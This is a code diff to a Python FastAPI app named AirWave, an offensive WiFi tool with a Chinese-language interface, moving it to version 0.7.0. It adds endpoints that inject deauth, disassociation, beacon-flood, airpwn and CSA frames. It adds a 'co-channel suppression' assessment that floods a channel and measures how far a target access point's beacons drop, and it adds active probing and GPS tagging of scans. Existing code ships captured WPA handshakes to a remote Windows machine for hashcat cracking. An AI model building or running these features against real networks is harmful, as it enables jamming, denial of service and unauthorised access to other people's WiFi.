@@ -2108,9 +3272,8 @@ def run_attack_from_asset(filename: str, params: Optional[dict] = None):
             attack_state["status"] = "uploading"
             attack_state["target"] = {"bssid": bssid, "channel": channel, "essid": essid}
 
-        win_host = config.get("windows_host", "").strip()
         win_user = config.get("windows_user", "").strip()
-        win_port = str(config.get("windows_port", 22))
+        win_host, win_port = resolve_endpoint(config)
         hashcat_path = config.get("hashcat_path", "")
         mask = config.get("hashcat_mask", "?d?d?d?d?d?d?d?d")
         mode = config.get("hashcat_mode", "22000")
@@ -2121,7 +3284,7 @@ def run_attack_from_asset(filename: str, params: Optional[dict] = None):
                 attack_state["result"] = {"error": "未配置 Windows 计算节点。请在「配置」页面填写 Windows IP 和用户名。"}
             return
 
-        log_attack(f"上传哈希到 {win_user}@{win_host}...")
+        log_attack(f"上传哈希到 {win_user}@{win_host}:{win_port}...")
 
         _hp = hashcat_path.replace("\\", "/")
         hashcat_dir = _hp.rsplit("/", 1)[0]
@@ -2246,6 +3409,7 @@ def run_attack_from_asset(filename: str, params: Optional[dict] = None):
 # FastAPI 路由
 # ============================================================
 app = FastAPI(title="WiFi Tool")
+app.include_router(gps_router)
 
 
 @app.middleware("http")
@@ -2262,11 +3426,44 @@ class ScanStartModel(BaseModel):
     continuous: Optional[bool] = None
 
 
+class ProbeStartModel(BaseModel):
+    ssids: Optional[List[str]] = None
+    dwell: Optional[float] = None
+
+
+class LabStartModel(BaseModel):
+    bssid: Optional[str] = None
+    channel: Optional[int] = None
+    seconds: Optional[int] = None
+    mode: Optional[str] = "passive"
+    frame: Optional[str] = "probe"
+    sta: Optional[str] = ""
+    ssids: Optional[str] = ""
+    rate: Optional[int] = 100
+    random_bssid: Optional[bool] = True
+    engine: Optional[str] = "scapy"
+    fill_mode: Optional[int] = 1
+    pps: Optional[int] = 550
+    payload: Optional[int] = 250
+
+
+class PhyStartModel(BaseModel):
+    channel: Optional[int] = 36
+    frames: Optional[int] = 300
+
+
+class RegdomainModel(BaseModel):
+    country: str = ""
+
+
+
 class ConfigModel(BaseModel):
     windows_host: str = ""
     windows_user: str = ""
     windows_password: str = ""
     windows_port: int = 22
+    windows_host_alt: str = ""
+    windows_port_alt: int = 6666
     hashcat_path: str = "C:\\Users\\7950x\\Desktop\\software i like\\AirWave\\hashcat-6.2.6\\hashcat.exe"
     hashcat_mask: str = "?d?d?d?d?d?d?d?d"
     hashcat_mode: str = "22000"
@@ -2331,18 +3528,17 @@ async def test_worker(cfg: ConfigModel):
     def add_step(name, ok, detail=""):
         results.append({"name": name, "ok": ok, "detail": detail})
     c = cfg.dict()
-    host = c["windows_host"].strip()
+    host, port = resolve_endpoint(c)
     user = c["windows_user"].strip()
-    port = str(c.get("windows_port") or 22)
     hashcat_path = c["hashcat_path"].strip()
     if not host:
-        add_step("配置检查", False, "Windows IP 未填写")
+        add_step("配置检查", False, "Windows IP 未填写（主/备用均为空）")
         return {"ok": False, "results": results}
     if not user:
         add_step("配置检查", False, "Windows 用户名未填写")
         return {"ok": False, "results": results}
     auth_type = "密码认证" if c.get("windows_password", "").strip() else "免密认证"
-    add_step("配置检查", True, f"{user}@{host}:{port}（{auth_type}）")
+    add_step("配置检查", True, f"{user}@{host}:{port}（{auth_type}，自动选通路）")
     # SSH 连通性
     try:
         r = subprocess.run(ssh_cmd(c) + ["whoami"], capture_output=True, text=True, timeout=15)
@@ -2450,6 +3646,347 @@ async def stop_scan():
     global scan_stop_flag
     scan_stop_flag = True
     return {"ok": True}
+
+
+@app.post("/api/probe/start")
+async def start_probe(req: Optional[ProbeStartModel] = None):
+    """启动主动 Probe。单网卡必须独占：扫描/攻击进行中直接拒绝。"""
+    global probe_state
+    with state_lock:
+        if scan_state.get("status") in ("scanning", "continuous"):
+            raise HTTPException(409, "扫描进行中，先停止扫描再做主动 Probe（同一块网卡不能同时发射和跳频）")
+        if attack_state.get("status") in ACTIVE_ATTACK_STATES or str(attack_state.get("status", "")).startswith("deauth_round_"):
+            raise HTTPException(409, "攻击进行中，先等攻击结束再做主动 Probe")
+        if probe_state.get("status") in ("starting", "running"):
+            raise HTTPException(409, "主动 Probe 正在运行，请等本轮结束")
+    targets = []
+    for s in ((req.ssids if req else None) or []):
+        s = str(s).strip()[:32]
+        if s and s not in targets:
+            targets.append(s)
+    dwell = 0.45
+    if req is not None and req.dwell is not None:
+        dwell = max(0.2, min(1.5, float(req.dwell)))
+    started = time.time()
+    with state_lock:
+        probe_state = {"status": "starting", "started_at": started, "finished_at": None,
+                       "targets": ["<broadcast>"] + targets, "channels": [], "disabled": [],
+                       "skipped": [], "dfs": [], "responses": [], "sent": 0, "error": "",
+                       "elapsed": 0}
+    threading.Thread(target=run_active_probe, args=(targets, dwell), daemon=True).start()
+    return {"ok": True, "started_at": started, "targets": ["<broadcast>"] + targets}
+
+
+@app.get("/api/probe/status")
+async def probe_status():
+    with state_lock:
+        data = dict(probe_state)
+    if data.get("started_at") and data.get("status") in ("starting", "running"):
+        data["elapsed"] = round(time.time() - float(data["started_at"]), 1)
+    return data
+
+
+@app.post("/api/lab/start")
+async def start_lab(req: LabStartModel):
+    """实验室：被动抓帧，或主动 Probe 探测；同一射频互斥。"""
+    global lab_state, lab_cancel_event
+    mode = (req.mode or "passive").strip().lower()
+    if mode not in ("passive", "active"):
+        raise HTTPException(400, "mode 只支持 passive / active")
+    frame = (req.frame or "probe").strip().lower()
+    lab_frames = {
+        "probe", "probe_response", "deauth", "disassoc", "beacon", "csa",
+        "csa_action", "quiet", "tim", "rts", "cts", "ack", "bar", "ba",
+        "pspoll", "delba", "airpwn", "prins", "beacon_flood",
+    }
+    if frame not in lab_frames:
+        raise HTTPException(400, f"不支持的帧类型: {frame}")
+    with state_lock:
+        if scan_state.get("status") in ("scanning", "continuous"):
+            raise HTTPException(409, "扫描进行中，先停止扫描再做实验室检测")
+        if attack_state.get("status") in ACTIVE_ATTACK_STATES or str(attack_state.get("status", "")).startswith("deauth_round_"):
+            raise HTTPException(409, "攻击进行中，先等攻击结束")
+        if probe_state.get("status") in ("starting", "running"):
+            raise HTTPException(409, "主动 Probe 正在运行")
+        if lab_state.get("status") in ("starting", "running"):
+            raise HTTPException(409, "实验室检测正在运行")
+        if assess_state.get("status") in ("starting", "running"):
+            raise HTTPException(409, "同信道压制评估正在运行")
+        target = None
+        if req.bssid:
+            for ap in scan_state.get("aps", []):
+                if str(ap.get("bssid", "")).lower() == req.bssid.lower():
+                    target = ap
+                    break
+        bssid = (target or {}).get("bssid") or (req.bssid or "")
+        channel = int((target or {}).get("channel") or req.channel or 0)
+        if not channel and frame == "beacon_flood":
+            # 单射频一次只能在一个信道发射；“随机”是本次启动随机选一个
+            # 非 DFS 信道，不是所有信道同时发射。
+            channel = random.choice([1, 6, 11, 36, 40, 44, 48,
+                                     149, 153, 157, 161, 165])
+        if not channel:
+            raise HTTPException(400, "需要目标信道：请先扫描并选择 AP，或传 channel")
+        seconds = max(5, min(3600, int(req.seconds or 15)))
+        essid = str((target or {}).get("essid") or "")
+        flood_ssids = str(req.ssids or "").strip()
+        if flood_ssids:
+            essid = flood_ssids.replace("\n", ",").split(",")[0].strip()[:32]
+        elif frame == "beacon_flood":
+            essid = "AirWave-Lab"
+        rate = max(10, min(1000, int(req.rate or 100)))
+        engine = str(req.engine or "scapy").strip().lower()
+        if engine not in ("scapy", "mdk4"):
+            engine = "scapy"
+        extra = {"ssids": flood_ssids, "rate": rate,
+                 "random_bssid": bool(req.random_bssid), "engine": engine}
+        started = time.time()
+        lab_state = {"status": "starting", "mode": mode, "phase": "starting",
+                     "started_at": started, "finished_at": None,
+                     "target": {"bssid": bssid, "channel": channel, "essid": essid,
+                                "protocol": (target or {}).get("protocol", ""),
+                                "pmf": (target or {}).get("pmf", ""),
+                                "frame": frame, "sta": (req.sta or "").strip().lower(),
+                                "ssids": flood_ssids, "rate": rate, "engine": engine},
+                     "seconds": seconds, "frames": [], "events": [], "summary": {},
+                     "sent": 0, "tx_log": [], "responses": [], "send_errors": [],
+                     "progress": 0, "elapsed": 0, "remaining": seconds, "error": "",
+                     "frame": frame, "sta": (req.sta or "").strip().lower()}
+    lab_cancel_event.clear()
+    if mode == "active":
+        threading.Thread(target=run_lab_active,
+                         args=(bssid, channel, seconds, essid,
+                               frame, (req.sta or "").strip().lower(), extra), daemon=True).start()
+    else:
+        threading.Thread(target=run_lab_detect,
+                         args=(bssid, channel, seconds), daemon=True).start()
+    return {"ok": True, "mode": mode, "frame": frame, "started_at": started,
+            "target": lab_state["target"], "seconds": seconds}
+
+
+@app.post("/api/lab/stop")
+async def stop_lab():
+    """停止当前实验室主动任务；保留已经发送的计数和样本。"""
+    with state_lock:
+        if lab_state.get("status") not in ("starting", "running"):
+            return {"ok": False, "message": "没有正在运行的实验室任务"}
+        lab_cancel_event.set()
+        lab_state["phase"] = "stopping"
+    try:
+        subprocess.run(["sudo", "-n", "pkill", "-f", "lab_inject.py"],
+                       capture_output=True, timeout=3)
+        subprocess.run(["sudo", "-n", "pkill", "-f", "airwave_mdk4_"],
+                       capture_output=True, timeout=3)
+    except Exception:
+        pass
+    return {"ok": True, "message": "已请求停止"}
+
+
+@app.get("/api/lab/status")
+async def lab_status():
+    with state_lock:
+        data = dict(lab_state)
+    if data.get("started_at") and data.get("status") in ("starting", "running"):
+        data["elapsed"] = round(time.time() - float(data["started_at"]), 1)
+    return data
+
+
+@app.post("/api/lab/assess/start")
+async def start_channel_assess(req: LabStartModel):
+    """同信道压制评估：基线 / 压制 / 恢复三段抓 Beacon，比较目标 AP 存活。"""
+    global assess_state, assess_cancel_event
+    with state_lock:
+        if scan_state.get("status") in ("scanning", "continuous"):
+            raise HTTPException(409, "扫描进行中，先停止扫描再做评估")
+        if lab_state.get("status") in ("starting", "running"):
+            raise HTTPException(409, "实验室检测正在运行")
+        if assess_state.get("status") in ("starting", "running"):
+            raise HTTPException(409, "同信道压制评估正在运行")
+        channel = int(req.channel or 0)
+        bssid = (req.bssid or "").strip().lower()
+        if not bssid:
+            # 没有 BSSID 也允许做“信道占用”统计；只有指定 AP 才判定存活。
+            pass
+        if not channel:
+            raise HTTPException(400, "需要目标信道")
+        seconds = max(8, min(120, int(req.seconds or 20)))
+        rate = max(10, min(1000, int(req.rate or 1000)))
+        ssids = str(req.ssids or "").strip()
+        if not ssids:
+            raise HTTPException(400, "同信道评估至少需要 SSID 列表")
+        fill_mode = 1 if int(req.fill_mode or 1) else 0
+        engine = str(req.engine or "data").strip().lower()
+        if engine not in ("cts", "rts", "data", "mdk4"):
+            engine = "data"
+        pps = max(10, min(1000, int(req.pps or 550)))
+        payload_len = max(1, min(2304, int(req.payload or 250)))
+        started = time.time()
+        assess_state = {
+            "status": "starting", "mode": "assess", "phase": "starting",
+            "started_at": started, "finished_at": None,
+            "channel": channel, "seconds": seconds,
+            "target": {"bssid": bssid, "channel": channel,
+                       "ssids": ssids, "rate": rate, "fill_mode": fill_mode,
+                       "engine": engine, "pps": pps, "payload": payload_len},
+            "progress": 0, "elapsed": 0, "baseline": {}, "during": {},
+            "after": {}, "verdict": "", "loss_pct": None, "error": "",
+            "ssids_count": len([x for x in ssids.replace("\n", ",").split(",") if x.strip()]),
+        }
+    assess_cancel_event.clear()
+    threading.Thread(target=run_channel_assessment,
+                     args=(channel, bssid, seconds, ssids, rate, fill_mode, engine, pps, payload_len),
+                     daemon=True).start()
+    return {"ok": True, "mode": "assess", "frame": "channel_assessment",
+            "channel": channel, "target": assess_state["target"], "seconds": seconds}
+
+
+@app.post("/api/lab/assess/stop")
+async def stop_channel_assess():
+    """停止同信道评估；helper 的 finally 会清理临时 pcap。"""
+    global assess_proc
+    if assess_state.get("status") not in ("starting", "running"):
+        return {"ok": False, "message": "没有正在运行的评估"}
+    assess_cancel_event.set()
+    assess_state["phase"] = "stopping"
+    try:
+        if assess_proc is not None and assess_proc.poll() is None:
+            assess_proc.terminate()
+    except Exception:
+        pass
+    return {"ok": True, "message": "已请求停止"}
+
+
+@app.get("/api/lab/assess/status")
+async def channel_assess_status():
+    data = dict(assess_state)
+    if data.get("started_at") and data.get("status") in ("starting", "running"):
+        data["elapsed"] = round(time.time() - float(data["started_at"]), 1)
+    return data
+
+
+def run_channel_assessment(channel, bssid, seconds, ssids, rate, fill_mode, engine="data", pps=550, payload_len=190):
+    """后台运行 channel_assessment.py，并把进度合入 assess_state。"""
+    global assess_state, assess_proc
+    started = time.time()
+    progress_path = f"/tmp/airwave_assess_{int(started)}_{uuid.uuid4().hex[:6]}.json"
+    helper = str(BASE_DIR / "channel_assessment.py")
+    payload = None
+    try:
+        if not os.path.exists(helper):
+            raise RuntimeError("缺少 channel_assessment.py，请先同步后端文件")
+        mon = ensure_monitor(load_config() or {})
+        cmd = ["sudo", "-n", "python3", helper,
+               "--iface", str(mon),
+               "--channel", str(channel), "--seconds", str(seconds),
+               "--rate", str(rate), "--ssids", ssids,
+               "--fill-mode", str(fill_mode),
+               "--engine", str(engine), "--pps", str(pps),
+               "--payload", str(payload_len),
+               "--progress-file", progress_path]
+        if bssid:
+            cmd += ["--bssid", bssid]
+        proc = subprocess.Popen(cmd, stdout=subprocess.DEVNULL,
+                                stderr=subprocess.DEVNULL, text=True)
+        assess_proc = proc
+        with state_lock:
+            assess_state.update({"status": "running", "phase": "baseline"})
+        while proc.poll() is None:
+            if assess_cancel_event.is_set() and proc.poll() is None:
+                proc.terminate()
+            try:
+                if os.path.exists(progress_path):
+                    with open(progress_path, "r", encoding="utf-8") as f:
+                        p = json.load(f)
+                    with state_lock:
+                        assess_state.update({
+                            "phase": p.get("phase") or "running",
+                            "progress": int(p.get("progress") or 0),
+                            "elapsed": round(time.time() - started, 1),
+                            "baseline": p.get("baseline") or {},
+                            "during": p.get("during") or {},
+                            "after": p.get("after") or {},
+                            "verdict": p.get("verdict") or "",
+                            "loss_pct": p.get("loss_pct"),
+                            "occupancy": p.get("occupancy") or {},
+                            "engine": p.get("engine"),
+                            "error": p.get("error") or "",
+                        })
+            except Exception:
+                pass
+            time.sleep(0.5)
+        if not payload and os.path.exists(progress_path):
+            with open(progress_path, "r", encoding="utf-8") as f:
+                payload = json.load(f)
+        if not payload:
+            raise RuntimeError("评估没有返回结果")
+        payload["status"] = "done" if payload.get("ok") else "error"
+        payload["phase"] = "done" if payload.get("ok") else "error"
+        payload["mode"] = "assess"
+        payload["frame"] = "channel_assessment"
+        payload["finished_at"] = time.time()
+        with state_lock:
+            assess_state = payload
+            assess_state["elapsed"] = round(time.time() - started, 1)
+            assess_state["progress"] = 100 if payload.get("ok") else assess_state.get("progress", 0)
+        try:
+            os.remove(progress_path)
+        except Exception:
+            pass
+    except Exception as exc:
+        with state_lock:
+            assess_state = {"status": "error", "mode": "assess", "phase": "error",
+                            "channel": channel, "target": {"bssid": bssid},
+                            "seconds": seconds, "error": str(exc)[:300],
+                            "progress": 0, "elapsed": round(time.time() - started, 1),
+                            "baseline": {}, "during": {}, "after": {}, "verdict": ""}
+
+
+@app.post("/api/phy/start")
+async def start_phy(req: Optional[PhyStartModel] = None):
+    """F05/F06：HT/VHT 带宽测试。单射频互斥，测试期间不能扫描/注入。"""
+    global phy_state
+    channel = int((req.channel if req else 36) or 36)
+    frames = int((req.frames if req else 300) or 300)
+    if not 1 <= channel <= 196:
+        raise HTTPException(400, "信道范围 1–196")
+    frames = max(50, min(2000, frames))
+    with state_lock:
+        if scan_state.get("status") in ("scanning", "continuous"):
+            raise HTTPException(409, "扫描进行中，先停止扫描再做 PHY 带宽测试")
+        if attack_state.get("status") in ACTIVE_ATTACK_STATES or str(attack_state.get("status", "")).startswith("deauth_round_"):
+            raise HTTPException(409, "攻击进行中，先等攻击结束")
+        if probe_state.get("status") in ("starting", "running"):
+            raise HTTPException(409, "主动 Probe 正在运行")
+        if lab_state.get("status") in ("starting", "running"):
+            raise HTTPException(409, "实验室检测正在运行")
+        if phy_state.get("status") in ("starting", "running"):
+            raise HTTPException(409, "PHY 带宽测试正在运行")
+        started = time.time()
+        phy_state = {"status": "starting", "started_at": started, "finished_at": None,
+                     "channel": channel, "frames": frames, "results": [],
+                     "current": "", "error": "", "progress_path": ""}
+    threading.Thread(target=run_phy_width_test, args=(channel, frames), daemon=True).start()
+    return {"ok": True, "channel": channel, "frames": frames, "started_at": started}
+
+
+@app.get("/api/phy/status")
+async def phy_status():
+    with state_lock:
+        data = dict(phy_state)
+    if data.get("status") in ("starting", "running"):
+        progress = data.get("progress_path") or str(BASE_DIR / "phy_test_progress.json")
+        if os.path.exists(progress):
+            try:
+                with open(progress, "r", encoding="utf-8") as f:
+                    live = json.load(f)
+                if isinstance(live, dict):
+                    data["results"] = live.get("results", data.get("results", []))
+                    data["current"] = live.get("current", data.get("current", ""))
+                    data["error"] = live.get("error", data.get("error", ""))
+            except Exception:
+                pass
+        data["elapsed"] = round(time.time() - float(data["started_at"]), 1) if data.get("started_at") else 0
+    return data
 
 
 @app.get("/api/library")
@@ -2618,10 +4155,72 @@ async def library_import(file: UploadFile = File(...)):
     return {"ok": True, "aps": len(load_library()["aps"])}
 
 
+@app.get("/api/time")
+async def system_time():
+    return {"ok": True, "timezone": APP_TIMEZONE,
+            "now": time.strftime("%Y-%m-%d %H:%M:%S"),
+            "utc_offset": time.strftime("%z"), "epoch": int(time.time())}
+
+
+@app.get("/api/ssids/public")
+async def public_ssid_list(count: int = 200):
+    """返回随包携带的公开 WiFi 数据集 SSID（WiGLE / Kaggle 授权数据）。"""
+    path = os.path.join(os.path.dirname(os.path.abspath(__file__)), "public_ssids.json")
+    try:
+        with open(path, "r", encoding="utf-8") as f:
+            data = json.load(f)
+    except Exception as e:
+        raise HTTPException(500, f"公开 SSID 数据集读取失败: {e}")
+    items = data.get("items") or []
+    count = max(1, min(2000, int(count or 500)))
+    picked = items[:count]
+    return {"ok": True, "count": len(picked), "total": len(items),
+            "source": data.get("source", ""), "area": data.get("area", ""),
+            "collected": data.get("collected", ""),
+            "items": picked}
+
+
 @app.get("/api/scan/status")
 async def scan_status():
     with state_lock:
-        return dict(scan_state)
+        out = dict(scan_state)
+        snapshot = gps_service.build_location_snapshot()
+        effective_location, effective_source, effective_reason = gps_service.effective_scan_location()
+        out["location"] = dict(effective_location)
+        out["location_sources"] = snapshot["sources"]
+        out["location_selection"] = {
+            "active_source": effective_source,
+            "selection_reason": effective_reason,
+            "selection_mode": snapshot["selection_mode"],
+            "fallback_sec": snapshot["fallback_sec"],
+            "stale_warn_sec": snapshot["stale_warn_sec"],
+            "priority_order": snapshot["priority_order"],
+        }
+        return out
+
+
+@app.get("/api/regdomain")
+async def regdomain_status():
+    country = get_regdomain()
+    return {"ok": True, "country": country, "supported": list(REG_COUNTRIES),
+            "bands": regdomain_band_hint(country)}
+
+
+@app.get("/api/radar/status")
+async def radar_status():
+    return get_radar_status()
+
+
+@app.post("/api/regdomain")
+async def regdomain_set(req: RegdomainModel):
+    country = (req.country or "").strip().upper()
+    if country not in REG_COUNTRIES:
+        raise HTTPException(400, "只支持 US / CN")
+    with state_lock:
+        if scan_state.get("status") in ("scanning", "continuous"):
+            raise HTTPException(409, "扫描进行中，先停止扫描再切换 regulatory")
+    result = set_regdomain(country)
+    return result
 
 
 @app.get("/api/scans")
@@ -2632,30 +4231,49 @@ async def list_scans():
         active_scan_id = scan_state.get("scan_id")
         active_status = scan_state.get("status")
     for f in sorted(SCANS_DIR.glob("scan_*.json"), key=lambda x: x.stat().st_mtime, reverse=True):
+        entry = {
+            "filename": f.name,
+            "scan_id": f.name.replace("scan_", "").replace(".live.json", "").replace(".json", ""),
+            "status": "error",
+            "live": f.name.endswith(".live.json"),
+            "timestamp": "", "started_at": "", "ended_at": "", "last_saved_at": "",
+            "duration": 0, "ap_count": 0, "station_count": 0,
+            "size_kb": round(f.stat().st_size / 1024, 1),
+            "error": "",
+        }
         try:
+            if f.stat().st_size == 0:
+                raise ValueError("空文件（写入中断）")
             with open(f, "r", encoding="utf-8") as fh:
                 data = json.load(fh)
-            is_live = f.name.endswith(".live.json")
+            is_live = entry["live"]
             if is_live and f.with_name(f.name.replace(".live.json", ".json")).exists():
                 continue  # 最终文件已写成，live 是残留，不要重复列一条
             status = str(data.get("status") or ("finished" if not is_live else "interrupted"))
             if is_live:
                 status = "running" if (data.get("scan_id") == active_scan_id and active_status == "scanning") else "interrupted"
-            scans.append({
-                "filename": f.name,
-                "scan_id": data.get("scan_id") or f.name.replace("scan_", "").replace(".live.json", "").replace(".json", ""),
+            entry.update({
+                "scan_id": data.get("scan_id") or entry["scan_id"],
                 "status": status,
-                "live": is_live,
                 "timestamp": data.get("timestamp", ""),
                 "started_at": data.get("started_at", ""),
                 "ended_at": data.get("ended_at", ""),
                 "last_saved_at": data.get("last_saved_at", ""),
                 "duration": data.get("duration", 0),
                 "ap_count": data.get("ap_count", 0),
-                "size_kb": round(f.stat().st_size / 1024, 1),
+                "station_count": data.get("station_count", 0),
             })
-        except Exception:
-            continue
+            # 旧快照没有 station_count 字段时，用关联客户端数 + 未关联设备数兜底
+            if not entry["station_count"]:
+                _ap_list = data.get("aps", []) or []
+                _client_total = 0
+                for _ap in _ap_list:
+                    _cl = _ap.get("clients") or []
+                    _client_total += len(_cl) if isinstance(_cl, list) else int(_ap.get("client_count") or 0)
+                entry["station_count"] = _client_total + len(data.get("unassociated", []) or [])
+        except Exception as e:
+            entry["error"] = f"JSON 解析失败: {str(e)[:80]}"
+        scans.append(entry)
     return {"scans": scans}
 
 
@@ -2670,6 +4288,10 @@ async def load_scan(filename: str):
     try:
         with open(fpath, "r", encoding="utf-8") as f:
             data = json.load(f)
+        known_set = {k.get("bssid", "").lower() for k in load_known()}
+        for _ap in data.get("aps", []):
+            _ap["tier"] = classify_ap_tier(_ap, known_set)
+            _ap["tier_label"] = AP_TIER_LABELS[_ap["tier"]]
         with state_lock:
             scan_state = {
                 "status": "done",
@@ -2683,6 +4305,7 @@ async def load_scan(filename: str):
                 "scan_id": data.get("scan_id", ""),
                 "ended_at": data.get("ended_at", ""),
                 "last_autosave_at": data.get("last_saved_at", ""),
+                "refresh_interval": max(1, int(load_config().get("scan_refresh", 2))),
             }
         return {"ok": True, "ap_count": len(data.get("aps", [])),
                 "unassociated_count": len(data.get("unassociated", []))}
@@ -2732,7 +4355,7 @@ async def attack_from_asset(req: AssetAttackModel):
 @app.get("/api/wordlists")
 async def get_wordlists():
     cfg = load_config()
-    if not cfg.get("windows_host") or not cfg.get("windows_user"):
+    if not resolve_endpoint(cfg)[0] or not cfg.get("windows_user"):
         return {"ok": False, "error": "未配置 Windows 计算节点", "files": []}
     try:
         files = list_wordlists(cfg)
@@ -2750,7 +4373,7 @@ class WordlistFilterModel(BaseModel):
 @app.post("/api/wordlists/filter")
 async def filter_wordlist_api(req: WordlistFilterModel):
     cfg = load_config()
-    if not cfg.get("windows_host") or not cfg.get("windows_user"):
+    if not resolve_endpoint(cfg)[0] or not cfg.get("windows_user"):
         return {"ok": False, "error": "未配置 Windows 计算节点"}
     try:
         return filter_wordlist(cfg, req.name, req.length, req.charset)
@@ -2783,16 +4406,28 @@ async def delete_known(bssid: str):
 @app.get("/api/assets")
 async def list_assets():
     files = []
+    lib = load_library()
+    ap_lib = lib.get("aps", {}) if isinstance(lib, dict) else {}
     for f in sorted(ASSETS_DIR.iterdir(), key=lambda x: x.stat().st_mtime, reverse=True):
         if f.is_file() and f.suffix in (".cap", ".hc22000", ".pcap"):
             st = f.stat()
             ftype = "哈希文件" if f.suffix == ".hc22000" else "抓包文件"
+            meta = {}
+            m = re.search(r"([0-9a-fA-F]{2}(?:[:-][0-9a-fA-F]{2}){5}|[0-9a-fA-F]{12})", f.name)
+            if m:
+                raw = m.group(1)
+                bssid = raw.replace("-", ":") if (":" in raw or "-" in raw) else ":".join(raw[i:i + 2] for i in range(0, 12, 2))
+                rec = ap_lib.get(bssid.lower(), {})
+                for k in ("protocol", "pmf", "essid", "channel"):
+                    if rec.get(k):
+                        meta[k] = rec[k]
             files.append({
                 "name": f.name,
                 "size": st.st_size,
                 "size_human": f"{st.st_size/1024:.1f} KB" if st.st_size < 1024*1024 else f"{st.st_size/1024/1024:.2f} MB",
                 "type": ftype,
                 "modified": time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(st.st_mtime)),
+                **meta,
             })
     return files
 
@@ -2826,7 +4461,7 @@ HTML_PAGE = r"""
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>AirWave v0.6.10</title>
+<title>AirWave v0.7.0</title>
 <style>
 @font-face {
   font-family: 'JetBrains Mono';
@@ -3184,6 +4819,78 @@ tr:hover { background: var(--bg3); }
   border-left-color: #f59e0b;
   background: rgba(245, 158, 11, 0.08);
 }
+.lab-tip {
+  position: relative;
+  display: inline-block;
+  cursor: help;
+  border-bottom: 1px dotted var(--text3);
+}
+.lab-tip::after {
+  content: attr(data-tip);
+  position: absolute;
+  left: 0;
+  top: calc(100% + 6px);
+  width: max-content;
+  max-width: 280px;
+  padding: 8px 10px;
+  border: 1px solid var(--border);
+  border-radius: 8px;
+  background: #1c2333;
+  color: var(--text);
+  font-size: 11px;
+  font-weight: 400;
+  line-height: 1.6;
+  white-space: normal;
+  box-shadow: 0 8px 24px rgba(0,0,0,.45);
+  opacity: 0;
+  visibility: hidden;
+  transform: translateY(-3px);
+  transition: opacity .12s, transform .12s, visibility .12s;
+  pointer-events: none;
+  z-index: 80;
+}
+.lab-tip:hover::after {
+  opacity: 1;
+  visibility: visible;
+  transform: translateY(0);
+}
+.flood-preset {
+  border: 1px solid var(--border);
+  background: var(--bg2);
+  color: var(--text2);
+  border-radius: 7px;
+  padding: 6px 10px;
+  font-size: 12px;
+  cursor: pointer;
+  transition: border-color .15s, color .15s, background .15s;
+}
+.flood-preset:hover {
+  border-color: #22d3ee;
+  color: var(--text);
+}
+.flood-preset.active {
+  border-color: #22d3ee;
+  color: #22d3ee;
+  background: rgba(34, 211, 238, .08);
+}
+.cond-tag {
+  display: inline-block;
+  padding: 2px 6px;
+  border-radius: 5px;
+  border: 1px solid var(--border);
+  background: var(--bg2);
+  color: var(--text2);
+  font-size: 10px;
+  line-height: 1.5;
+  margin: 2px 4px 0 0;
+  white-space: nowrap;
+}
+.cond-tag.ok { color: #4ade80; border-color: rgba(74, 222, 128, .35); background: rgba(74, 222, 128, .08); }
+.cond-tag.opt { color: #fbbf24; border-color: rgba(251, 191, 36, .35); background: rgba(251, 191, 36, .08); }
+.cond-tag.req { color: #f87171; border-color: rgba(248, 113, 113, .35); background: rgba(248, 113, 113, .08); }
+.cond-tag.info { color: #22d3ee; border-color: rgba(34, 211, 238, .35); background: rgba(34, 211, 238, .08); }
+.cond-tag.warn { color: #fb923c; border-color: rgba(251, 146, 60, .35); background: rgba(251, 146, 60, .08); }
+.cond-tag.bad { color: #ef4444; border-color: rgba(239, 68, 68, .35); background: rgba(239, 68, 68, .08); }
 .detail-note.ok {
   color: #4ade80;
   border-left-color: #22c55e;
@@ -3301,11 +5008,13 @@ button, .tab, .btn, .btn-sm { touch-action: manipulation; -webkit-user-select: n
 <body>
 
 <div class="header">
-  <h1><span class="dot"></span> AirWave <span style="font-size:12px; font-weight:400; color:var(--text2); font-family:var(--font-code);">v0.6.10</span></h1>
+  <h1><span class="dot"></span> AirWave <span style="font-size:12px; font-weight:400; color:var(--text2); font-family:var(--font-code);">v0.7.0</span></h1>
   <div class="tabs">
     <button class="tab active" onclick="switchTab('scan')">扫描</button>
+    <button class="tab" onclick="switchTab('gps')">定位</button>
     <button class="tab" onclick="switchTab('assets')">资产</button>
     <button class="tab" onclick="switchTab('attack')">攻击</button>
+    <button class="tab" onclick="switchTab('lab')">实验室</button>
     <button class="tab" onclick="switchTab('known')">已知 WiFi</button>
     <button class="tab" onclick="switchTab('library')">资源库</button>
     <button class="tab" onclick="switchTab('config')">配置</button>
@@ -3327,16 +5036,58 @@ button, .tab, .btn, .btn-sm { touch-action: manipulation; -webkit-user-select: n
       <div style="display:flex; gap:12px; align-items:center; flex-wrap:wrap;">
         <button id="scan-btn" class="btn btn-primary" onclick="toggleScan()">扫描一次（45 秒）</button>
         <button id="scan-cont-btn" class="btn btn-ghost" onclick="continueScan()">继续扫描（不停）</button>
+        <button id="reg-btn" class="btn btn-ghost" onclick="toggleRegdomain()" title="切换 regulatory US / CN" style="font-family:var(--font-code);font-size:12px;">REG --</button>
+        <span id="reg-label" class="badge" style="background:rgba(168,85,247,0.15);color:#c084fc;font-family:var(--font-code);font-size:11px;letter-spacing:0.04em;font-weight:600;" title="当前 regulatory">当前频域：--</span>
+        <span id="radar-label" class="badge" style="background:rgba(245,158,11,0.15);color:#fbbf24;font-family:var(--font-code);font-size:11px;letter-spacing:0.04em;font-weight:600;" title="radar detection 状态">RADAR: 读取中…</span>
         <button class="btn btn-ghost" onclick="toggleScanHistory()" style="font-size:13px;">📂 历史扫描 (<span id="history-count">0</span>)</button>
+        <span id="scan-band" class="badge" style="background:rgba(59,130,246,0.16);color:#60a5fa;font-family:var(--font-code);font-size:11px;letter-spacing:0.04em;">SCAN IDLE</span>
         <span style="color:var(--text2); font-size:13px;" id="scan-info"></span>
+      </div>
+      <div style="display:flex; gap:8px; align-items:center; flex-wrap:wrap; margin-top:10px;">
+        <label style="display:flex;align-items:center;gap:7px;font-size:13px;color:var(--text2);cursor:pointer;user-select:none;">
+          <input id="probe-toggle" type="checkbox" onchange="toggleProbeSwitch()" style="width:16px;height:16px;accent-color:var(--accent);cursor:pointer;">
+          Probe 开关
+        </label>
+        <span style="font-size:12px;color:var(--text3);">开 = 立即执行一次，完成后自动关闭</span>
+      </div>
+      <div style="display:flex; gap:8px; align-items:center; flex-wrap:wrap; margin-top:8px;">
